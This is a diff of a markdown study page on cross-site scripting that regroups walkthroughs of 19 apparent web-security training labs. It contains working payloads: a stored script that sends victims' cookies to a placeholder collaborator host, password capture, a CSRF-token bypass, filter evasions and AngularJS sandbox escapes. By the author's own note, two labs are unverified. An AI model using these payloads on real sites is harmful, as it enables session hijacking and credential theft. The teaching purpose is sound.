@@ -2,38 +2,16 @@
 
 # Cross-site scripting (XSS)
 
-> **In plain words:** An attacker's script runs inside a website that the victim trusts.
+| At a glance | |
+|---|---|
+| **What it means** | An attacker's script runs inside a website that the victim trusts. |
+| **What can go wrong** | Cookies and passwords are stolen, and actions are done as the victim. |
+| **Best fix** | Encode output before displaying it. |
+| **Practice** | 19 labs, step by step |
 
-Imagine leaving a sticky note on a shop window, and everyone who reads it does what the note says. That's XSS: your note is a script, and the readers are other people's browsers. This page has the most labs, so take breaks!
+**Go to:** [What it is](#what-it-is) · [Types of XSS](#types-of-xss) · [Impact](#impact) · [Labs: what an attacker can do](#labs-what-an-attacker-can-do) · [Labs: between HTML tags](#labs-between-html-tags) · [Labs: inside HTML attributes](#labs-inside-html-attributes) · [Labs: inside JavaScript](#labs-inside-javascript) · [Labs: AngularJS sandbox escapes](#labs-angularjs-sandbox-escapes) · [Mitigation](#mitigation)
 
-**On this page:** [So, what is it?](#so-what-is-it) · [Types of XSS](#types-of-xss) · [Impact: why should you care?](#impact-why-should-you-care) · [Labs: what an attacker can do](#labs-what-an-attacker-can-do) · [Labs: between HTML tags](#labs-between-html-tags) · [Labs: inside HTML attributes](#labs-inside-html-attributes) · [Labs: inside JavaScript](#labs-inside-javascript) · [Labs: AngularJS sandbox escapes](#labs-angularjs-sandbox-escapes) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
-
-<details>
-<summary><b>Jump to a lab (19)</b></summary>
-
-1. [Steal cookies](#lab-steal-cookies)
-2. [Capture passwords](#lab-capture-passwords)
-3. [Use XSS to bypass CSRF protection](#lab-use-xss-to-bypass-csrf-protection)
-4. [Nothing is encoded](#lab-nothing-is-encoded)
-5. [Most tags and attributes blocked](#lab-most-tags-and-attributes-blocked)
-6. [Only custom tags allowed](#lab-only-custom-tags-allowed)
-7. [Event handlers and href blocked](#lab-event-handlers-and-href-blocked)
-8. [Some SVG tags allowed](#lab-some-svg-tags-allowed)
-9. [Angle brackets encoded in an attribute](#lab-angle-brackets-encoded-in-an-attribute)
-10. [Stored XSS in a link](#lab-stored-xss-in-a-link)
-11. [Canonical link tag](#lab-canonical-link-tag)
-12. [Event with encoded characters](#lab-event-with-encoded-characters)
-13. [Close the script block](#lab-close-the-script-block)
-14. [Break out of a string](#lab-break-out-of-a-string)
-15. [Quotes escaped, backslash not escaped](#lab-quotes-escaped-backslash-not-escaped)
-16. [Some characters blocked](#lab-some-characters-blocked)
-17. [Template literal](#lab-template-literal)
-18. [Sandbox escape without strings](#lab-sandbox-escape-without-strings)
-19. [Sandbox escape and CSP](#lab-sandbox-escape-and-csp)
-
-</details>
-
-## So, what is it?
+## What it is
 
 An attacker gets their own JavaScript into a web page. The victim's browser runs it as if it came from the site.
 
@@ -57,9 +35,7 @@ An attacker gets their own JavaScript into a web page. The victim's browser runs
 
 DOM-based XSS has its own page: [DOM-based XSS](20-dom-based-xss.md).
 
-## Impact: why should you care?
-
-It looks like a harmless little pop-up. It isn't:
+## Impact
 
 - Stolen data
 - Actions performed as the victim
@@ -72,15 +48,16 @@ It looks like a harmless little pop-up. It isn't:
 
 ## Labs: what an attacker can do
 
-Remember the golden question: where does my text land? Ask it before every lab.
+Select a lab to open its steps.
 
-### Lab: Steal cookies
+<details>
+<summary><b>Lab 1: Steal cookies</b></summary>
 
-**Your goal:** Take over the session of someone who reads the comments.
+**Goal:** Take over the session of someone who reads the comments.
 
-**The method:** A stored script sends each reader's cookie to you.
+**Method:** A stored script sends each reader's cookie to you.
 
-**Let's do it, step by step**
+**Steps**
 
 1. Post a comment with this payload:
 
@@ -95,13 +72,16 @@ fetch('https://YOUR-COLLABORATOR', {method: 'POST', mode: 'no-cors', body: docum
 
 **When it doesn't work:** the victim may be logged out, the cookie may be `HttpOnly`, or the session may be tied to an IP address or already expired.
 
-### Lab: Capture passwords
+</details>
 
-**Your goal:** Collect a username and password.
+<details>
+<summary><b>Lab 2: Capture passwords</b></summary>
 
-**The method:** A password manager fills in your fake fields, and the script reads them. It only works if the victim's manager does this.
+**Goal:** Collect a username and password.
 
-**Let's do it, step by step**
+**Method:** A password manager fills in your fake fields, and the script reads them. It only works if the victim's manager does this.
+
+**Steps**
 
 1. Post this comment:
 
@@ -113,13 +93,16 @@ fetch('https://YOUR-COLLABORATOR', {method: 'POST', mode: 'no-cors', body: docum
 2. Poll **Collaborator** for the login details.
 3. Log in as the victim.
 
-### Lab: Use XSS to bypass CSRF protection
+</details>
 
-**Your goal:** Change the email address of everyone who reads your comment.
+<details>
+<summary><b>Lab 3: Use XSS to bypass CSRF protection</b></summary>
 
-**The method:** The script runs on the site itself, so it can simply read the CSRF token.
+**Goal:** Change the email address of everyone who reads your comment.
 
-**Let's do it, step by step**
+**Method:** The script runs on the site itself, so it can simply read the CSRF token.
+
+**Steps**
 
 1. Log in and confirm that the email form uses a CSRF token.
 2. Post this comment:
@@ -141,17 +124,20 @@ function handleResponse() {
 
 3. Each reader's address changes. An attacker could now request a password reset.
 
+</details>
+
 ## Labs: between HTML tags
 
 The right payload depends on two things: **where** your text lands in the page, and **what the site does to it** first. So always search for a harmless word and look where it appears.
 
-### Lab: Nothing is encoded
+<details>
+<summary><b>Lab 4: Nothing is encoded</b></summary>
 
-**Your goal:** Show an alert.
+**Goal:** Show an alert.
 
-**The method:** Your text lands between tags, so you can add a tag of your own.
+**Method:** Your text lands between tags, so you can add a tag of your own.
 
-**Let's do it, step by step**
+**Steps**
 
 1. **Reflected version:** put this in the search box. **Stored version:** put it in a comment.
 
@@ -163,13 +149,16 @@ The right payload depends on two things: **where** your text lands in the page, 
 
 If `script` is blocked, try `<img src=1 onerror=alert(1)>`.
 
-### Lab: Most tags and attributes blocked
+</details>
 
-**Your goal:** Call `print()` in the victim's browser.
+<details>
+<summary><b>Lab 5: Most tags and attributes blocked</b></summary>
 
-**The method:** Let Intruder find the few tags and events that the filter forgot.
+**Goal:** Call `print()` in the victim's browser.
 
-**Let's do it, step by step**
+**Method:** Let Intruder find the few tags and events that the filter forgot.
+
+**Steps**
 
 1. Search for `<img src=1 onerror=print()>` and see that it is blocked.
 2. Send the request to Intruder and set the search value to `<§§>`.
@@ -181,13 +170,16 @@ If `script` is blocked, try `<img src=1 onerror=alert(1)>`.
 <iframe src="https://YOUR-LAB-ID.web-security-academy.net/?search=%22%3E%3Cbody%20onresize=print()%3E" onload=this.style.width='100px'></iframe>
 ```
 
-### Lab: Only custom tags allowed
+</details>
 
-**Your goal:** Show the victim's cookie in an alert.
+<details>
+<summary><b>Lab 6: Only custom tags allowed</b></summary>
 
-**The method:** A made-up tag can still have an event. `#x` in the URL moves the focus to it, which runs the script.
+**Goal:** Show the victim's cookie in an alert.
 
-**Let's do it, step by step**
+**Method:** A made-up tag can still have an event. `#x` in the URL moves the focus to it, which runs the script.
+
+**Steps**
 
 1. This is the tag:
 
@@ -203,13 +195,16 @@ location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+o
 </script>
 ```
 
-### Lab: Event handlers and href blocked
+</details>
 
-**Your goal:** Make a link that runs a script when clicked.
+<details>
+<summary><b>Lab 7: Event handlers and href blocked</b></summary>
 
-**The method:** An SVG animation sets the link address for you, so you never write `href=` on the link.
+**Goal:** Make a link that runs a script when clicked.
 
-**Let's do it, step by step**
+**Method:** An SVG animation sets the link address for you, so you never write `href=` on the link.
+
+**Steps**
 
 1. Use Intruder to find the allowed tags.
 2. Take this payload. The words "Click me" invite the user to click:
@@ -220,13 +215,16 @@ location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+o
 
 3. URL-encode it and place it in the `search` parameter.
 
-### Lab: Some SVG tags allowed
+</details>
 
-**Your goal:** Show an alert.
+<details>
+<summary><b>Lab 8: Some SVG tags allowed</b></summary>
 
-**The method:** The filter forgot an SVG animation event.
+**Goal:** Show an alert.
 
-**Let's do it, step by step**
+**Method:** The filter forgot an SVG animation event.
+
+**Steps**
 
 1. Test tags with Intruder. `<svg>`, `<animatetransform>`, `<title>` and `<image>` return 200.
 2. Test events with `<svg><animatetransform%20§§=1>`. Only `onbegin` returns 200.
@@ -236,17 +234,20 @@ location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+o
 https://YOUR-LAB-ID.web-security-academy.net/?search="><svg><animatetransform onbegin=alert(1)>
 ```
 
+</details>
+
 ## Labs: inside HTML attributes
 
 If nothing is encoded, close the attribute and the tag: `"><script>alert(document.domain)</script>`
 
-### Lab: Angle brackets encoded in an attribute
+<details>
+<summary><b>Lab 9: Angle brackets encoded in an attribute</b></summary>
 
-**Your goal:** Show an alert without using `<` or `>`.
+**Goal:** Show an alert without using `<` or `>`.
 
-**The method:** Stay inside the tag and add an event to it.
+**Method:** Stay inside the tag and add an event to it.
 
-**Let's do it, step by step**
+**Steps**
 
 1. Search for a word and find it inside double quotes in the response.
 2. Search for:
@@ -259,25 +260,31 @@ If nothing is encoded, close the attribute and the tag: `"><script>alert(documen
 
 **Another way:** `" autofocus onfocus=alert(document.domain) x="` needs no mouse. The final `x="` repairs the remaining HTML.
 
-### Lab: Stored XSS in a link
+</details>
 
-**Your goal:** Run a script when someone clicks your name.
+<details>
+<summary><b>Lab 10: Stored XSS in a link</b></summary>
 
-**The method:** The **Website** field becomes a link, and `javascript:` is a kind of address.
+**Goal:** Run a script when someone clicks your name.
 
-**Let's do it, step by step**
+**Method:** The **Website** field becomes a link, and `javascript:` is a kind of address.
+
+**Steps**
 
 1. Post a comment and see that the website is used in `href`.
 2. Post another with `javascript:alert(1)` as the website.
 3. Click your name above the comment.
 
-### Lab: Canonical link tag
+</details>
 
-**Your goal:** Run a script from an invisible tag.
+<details>
+<summary><b>Lab 11: Canonical link tag</b></summary>
 
-**The method:** The URL is copied into the page's canonical link, which tells search engines the main version of a page. You add a keyboard shortcut to it.
+**Goal:** Run a script from an invisible tag.
 
-**Let's do it, step by step**
+**Method:** The URL is copied into the page's canonical link, which tells search engines the main version of a page. You add a keyboard shortcut to it.
+
+**Steps**
 
 1. Open the page with:
 
@@ -290,13 +297,16 @@ If nothing is encoded, close the attribute and the tag: `"><script>alert(documen
    - macOS: `Ctrl+Alt+X`
    - Linux: `Alt+X`
 
-### Lab: Event with encoded characters
+</details>
 
-**Your goal:** Run a script when someone clicks your name.
+<details>
+<summary><b>Lab 12: Event with encoded characters</b></summary>
 
-**The method:** Inside `onclick`, the browser decodes HTML before running the script. An encoded quote passes the filter and turns into a real one.
+**Goal:** Run a script when someone clicks your name.
 
-**Let's do it, step by step**
+**Method:** Inside `onclick`, the browser decodes HTML before running the script. An encoded quote passes the filter and turns into a real one.
+
+**Steps**
 
 1. Post a comment with a website address and find it inside `onclick`.
 2. Post another with this website:
@@ -307,15 +317,18 @@ http://foo?&apos;-alert(1)-&apos;
 
 3. Click your name.
 
+</details>
+
 ## Labs: inside JavaScript
 
-### Lab: Close the script block
+<details>
+<summary><b>Lab 13: Close the script block</b></summary>
 
-**Your goal:** Show an alert when quotes are escaped.
+**Goal:** Show an alert when quotes are escaped.
 
-**The method:** The browser reads HTML before JavaScript, so `</script>` ends the block even inside a string.
+**Method:** The browser reads HTML before JavaScript, so `</script>` ends the block even inside a string.
 
-**Let's do it, step by step**
+**Steps**
 
 1. Search for a word and confirm that it appears inside a `<script>` block.
 2. Send `test'payload`. The quote gets a backslash.
@@ -325,13 +338,16 @@ http://foo?&apos;-alert(1)-&apos;
 </script><script>alert(1)</script>
 ```
 
-### Lab: Break out of a string
+</details>
 
-**Your goal:** Show an alert when angle brackets are encoded.
+<details>
+<summary><b>Lab 14: Break out of a string</b></summary>
 
-**The method:** Close the string, run your code and keep the rest valid.
+**Goal:** Show an alert when angle brackets are encoded.
 
-**Let's do it, step by step**
+**Method:** Close the string, run your code and keep the rest valid.
+
+**Steps**
 
 1. Confirm that your word appears inside a quoted JavaScript string.
 2. Send:
@@ -342,13 +358,16 @@ http://foo?&apos;-alert(1)-&apos;
 
 **Other forms:** `';alert(1)//` and `'+alert(1)+'`
 
-### Lab: Quotes escaped, backslash not escaped
+</details>
 
-**Your goal:** Show an alert although quotes are protected.
+<details>
+<summary><b>Lab 15: Quotes escaped, backslash not escaped</b></summary>
 
-**The method:** Your own backslash cancels the one that the site adds.
+**Goal:** Show an alert although quotes are protected.
 
-**Let's do it, step by step**
+**Method:** Your own backslash cancels the one that the site adds.
+
+**Steps**
 
 1. Send `test'payload`. The quote becomes `\'`.
 2. Send `test\payload`. The backslash is unchanged.
@@ -358,13 +377,16 @@ http://foo?&apos;-alert(1)-&apos;
 \'-alert(1)//
 ```
 
-### Lab: Some characters blocked
+</details>
 
-**Your goal:** Show an alert containing `1337`.
+<details>
+<summary><b>Lab 16: Some characters blocked</b></summary>
 
-**The method:** `throw` passes a value to an error handler without brackets, as in `onerror=alert;throw 1`.
+**Goal:** Show an alert containing `1337`.
 
-**Let's do it, step by step**
+**Method:** `throw` passes a value to an error handler without brackets, as in `onerror=alert;throw 1`.
+
+**Steps**
 
 1. Open:
 
@@ -382,13 +404,16 @@ https://YOUR-LAB-ID.web-security-academy.net/post?postId=5&'},x=x=%3E{throw/**/o
 
 More: [XSS without parentheses](https://portswigger.net/research/xss-without-parentheses-and-semi-colons).
 
-### Lab: Template literal
+</details>
 
-**Your goal:** Show an alert when quotes and brackets are all encoded.
+<details>
+<summary><b>Lab 17: Template literal</b></summary>
 
-**The method:** Text between backticks may contain `${...}`, which JavaScript runs.
+**Goal:** Show an alert when quotes and brackets are all encoded.
 
-**Let's do it, step by step**
+**Method:** Text between backticks may contain `${...}`, which JavaScript runs.
+
+**Steps**
 
 1. Confirm that your word appears between backticks.
 2. Search for:
@@ -397,19 +422,22 @@ More: [XSS without parentheses](https://portswigger.net/research/xss-without-par
 ${alert(1)}
 ```
 
+</details>
+
 ## Labs: AngularJS sandbox escapes
 
 Some old AngularJS versions tried to keep template code in a "sandbox". For the simple case without one, see [DOM-based XSS](20-dom-based-xss.md).
 
-### Lab: Sandbox escape without strings
+<details>
+<summary><b>Lab 18: Sandbox escape without strings</b></summary>
 
-**Your goal:** Show an alert without quotes.
+**Goal:** Show an alert without quotes.
 
-**The method:** Change how AngularJS checks characters, then build the text `x=alert(1)` from character numbers.
+**Method:** Change how AngularJS checks characters, then build the text `x=alert(1)` from character numbers.
 
 *This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
 
-**Let's do it, step by step**
+**Steps**
 
 1. Open:
 
@@ -419,15 +447,18 @@ https://YOUR-LAB-ID.web-security-academy.net/?search=1&toString().constructor.pr
 
 2. The numbers spell `x=alert(1)`, and the `orderBy` filter runs it.
 
-### Lab: Sandbox escape and CSP
+</details>
 
-**Your goal:** Show the victim's cookie although CSP is active.
+<details>
+<summary><b>Lab 19: Sandbox escape and CSP</b></summary>
 
-**The method:** AngularJS runs its own events, such as `ng-focus`, so CSP doesn't see an inline script.
+**Goal:** Show the victim's cookie although CSP is active.
+
+**Method:** AngularJS runs its own events, such as `ng-focus`, so CSP doesn't see an inline script.
 
 *This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
 
-**Let's do it, step by step**
+**Steps**
 
 1. Put this on the exploit server and deliver it:
 
@@ -439,9 +470,9 @@ location='https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cinput%20id=x%2
 
 2. `#x` focuses the field, and `orderBy` finds the window object and calls `alert`.
 
-## Mitigation: how do we fix it?
+</details>
 
-Now protect your own readers:
+## Mitigation
 
 - Encode output before displaying it.
 - Validate input against allowed values.
@@ -455,9 +486,5 @@ Now protect your own readers:
 - Avoid inline JavaScript.
 
 ---
-
-### Before you go
-
-That's a lot of alerts! If you did even five of them, you understand XSS better than most. Next, the same trick without the server.
 
 Previous: [DDL hijacking](18-ddl-hijacking.md) | Next: [DOM-based XSS](20-dom-based-xss.md)
